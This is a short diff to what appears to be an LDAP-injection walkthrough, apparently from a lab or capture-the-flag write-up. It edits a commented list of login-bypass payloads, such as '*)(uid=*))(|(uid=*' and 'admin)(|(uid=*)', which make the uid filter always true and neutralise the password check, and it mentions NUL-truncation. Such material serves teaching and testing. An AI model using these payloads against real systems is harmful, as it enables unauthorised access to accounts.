@@ -138,7 +138,7 @@ the cleanest LDAP-injection tell — note it, you will need it as proof.
 # Goal: make the uid sub-filter always-true and neutralise the password clause.
 
 # Wildcard-everything (works when password clause is dropped by a trailing comment-like break):
-#   username = *)(uid=*))(|(uid=*    password = <REDACTED>
+#   username = *)(uid=*))(|(uid=*    password = anything
 # Always-true admin (OR uid=*):
 #   username = admin)(|(uid=*)       (note: leaves one extra ')' — see below)
 # NUL-truncate the password clause (C-backed servers):
